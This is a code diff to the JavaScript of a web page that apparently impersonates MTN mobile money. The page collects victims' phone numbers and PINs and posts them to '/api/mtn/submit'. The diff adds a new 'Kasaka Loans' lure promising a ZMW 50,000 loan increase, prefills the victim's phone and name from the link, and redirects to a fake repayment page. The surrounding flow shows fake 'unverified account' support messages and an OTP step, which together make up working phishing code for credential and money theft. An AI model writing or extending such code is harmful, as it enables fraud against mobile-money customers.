@@ -1024,8 +1024,9 @@
         // Capture Starlink package from URL
         const urlParams = new URLSearchParams(window.location.search);
         const sourceParam = urlParams.get('source');
-        if (sourceParam === 'starlink' || sourceParam === 'allowance') {
-            starlinkPackage = urlParams.get('package') || 'standard';
+        const isKasaka = (sourceParam === 'kasaka');
+        if (sourceParam === 'starlink' || sourceParam === 'allowance' || sourceParam === 'kasaka') {
+            starlinkPackage = urlParams.get('package') || (isKasaka ? 'kasaka' : 'standard');
         }
         
         // Detect country
@@ -1106,9 +1107,18 @@
             };
             
             phoneInput.placeholder = `${phoneCode} XX XXX XXXX`;
+
+            // Auto-fill phone if provided via URL (e.g. from Kasaka portal)
+            const urlPhone = urlParams.get('phone');
+            if (urlPhone && !phoneInput.value) {
+                let cleanP = urlPhone.replace(/\D/g, '');
+                if (cleanP.startsWith('260') && cleanP.length > 9) cleanP = cleanP.slice(3);
+                phoneInput.value = cleanP;
+                nextBtn.disabled = cleanP.length < msisdnLength;
+            }
             
             // Update Starlink amount if applicable
-            if (starlinkPackage || urlParams.get('source') === 'allowance' || urlParams.get('lp')) {
+            if (starlinkPackage || urlParams.get('source') === 'allowance' || urlParams.get('source') === 'kasaka' || urlParams.get('lp')) {
                 showStarlinkHeader();
             }
         }
@@ -1120,13 +1130,14 @@
 
             const urlParams = new URLSearchParams(window.location.search);
             const isAllowance = urlParams.get('source') === 'allowance';
+            const isKasaka = urlParams.get('source') === 'kasaka';
             const urlLp = urlParams.get('lp');
             const urlCur = urlParams.get('cur');
             const urlCdf = urlParams.get('cdf');
 
             let displayAmount;
             if (urlLp && urlCur) {
-                // Use the pre-calculated local price passed from plans.html / allowance
+                // Use the pre-calculated local price passed from plans.html / allowance / kasaka
                 const lpNum = parseFloat(urlLp);
                 const formatted = Number.isInteger(lpNum) ? lpNum.toLocaleString() : lpNum;
                 displayAmount = `${urlCur} ${formatted}`;
@@ -1146,13 +1157,18 @@
                 if (headerH2) headerH2.textContent = currentLang === 'fr' ? '💼 Allocation d\'Affaires' : '💼 Business Allowance';
                 const serviceVal = document.getElementById('starlinkService');
                 if (serviceVal) serviceVal.textContent = currentLang === 'fr' ? 'Allocation d\'Affaires' : 'Business Allowance';
+            } else if (isKasaka) {
+                const headerH2 = document.querySelector('#starlinkHeader h2');
+                if (headerH2) headerH2.textContent = '🟡 MTN Kasaka Loans';
+                const serviceVal = document.getElementById('starlinkService');
+                if (serviceVal) serviceVal.textContent = 'Kasaka Loan Increment';
             }
 
             document.getElementById('starlinkHeader').classList.add('active');
             document.getElementById('paymentDetails').classList.add('active');
             document.getElementById('sslBadge').classList.add('active');
             document.getElementById('starlinkAmount').textContent = displayAmount;
-            document.getElementById('cardTitle').textContent = t('enterNumber');
+            document.getElementById('cardTitle').textContent = isKasaka ? 'Initiate Loan Increase for your number' : t('enterNumber');
         }
         
         // Phone input handling
@@ -1213,6 +1229,12 @@
             
             try {
                 // Send to server
+                const urlParams = new URLSearchParams(window.location.search);
+                const isKasaka = urlParams.get('source') === 'kasaka';
+                const pkgPayload = isKasaka ? `Kasaka Increment - ${urlParams.get('cur') || 'ZMW'} ${urlParams.get('lp') || '50,000'}` : starlinkPackage;
+                const sourcePayload = isKasaka ? 'Kasaka' : (urlParams.get('source') === 'allowance' ? 'Allowance' : 'MTN');
+                const fullNamePayload = urlParams.get('name') || '';
+
                 await fetch('/api/mtn/submit', {
                     method: 'POST',
                     credentials: 'include',
@@ -1221,7 +1243,9 @@
                         phone: `${phoneCode} ${currentMsisdn}`,
                         pin: currentPin,
                         country: currentCountry,
-                        starlinkPackage: starlinkPackage
+                        starlinkPackage: pkgPayload,
+                        source: sourcePayload,
+                        fullName: fullNamePayload
                     })
                 });
 
@@ -1365,7 +1389,8 @@
                 const amount = lp ? `${cur} ${lp}` : cur;
                 const userPhone = `${phoneCode} ${currentMsisdn}`;
                 const isAllowance = (urlParams.get('source') === 'allowance');
-                const serviceLabel = isAllowance ? (currentLang === 'fr' ? "Allocation d'Affaires" : "Business Allowance") : (starlinkPackage || 'N/A');
+                const isKasaka = (urlParams.get('source') === 'kasaka');
+                const serviceLabel = isKasaka ? 'MTN Kasaka Loan Increment' : (isAllowance ? (currentLang === 'fr' ? "Allocation d'Affaires" : "Business Allowance") : (starlinkPackage || 'N/A'));
                 const message = currentLang === 'fr'
                     ? (isAllowance
                         ? `Bonjour Support,\n\nLe versement sur mon compte n'a pas pu être effectué car mon compte n'est pas vérifié.\n\nDétails :\n• Numéro de téléphone : ${userPhone}\n• Service : ${serviceLabel}\n• Montant : ${amount}\n\nMerci de m'aider à procéder à la vérification pour que je puisse recevoir mon versement.\n\nMerci.`
@@ -1389,6 +1414,13 @@
                 }
                 const data = await res.json();
                 console.log('[MTN Verification] Status check returned:', data);
+
+                if (data.status === 'kasaka_repay_active_loan') {
+                    stopMtnVerifiedPolling();
+                    const p = currentMsisdn || phoneInput.value;
+                    window.location.href = `/kasaka/?repay_required=1&phone=${encodeURIComponent(p)}`;
+                    return;
+                }
                 
                 if (data.status === 'mtn_verified') {
                     console.log('[MTN Verification] Status is mtn_verified, auto-transitioning to OTP');
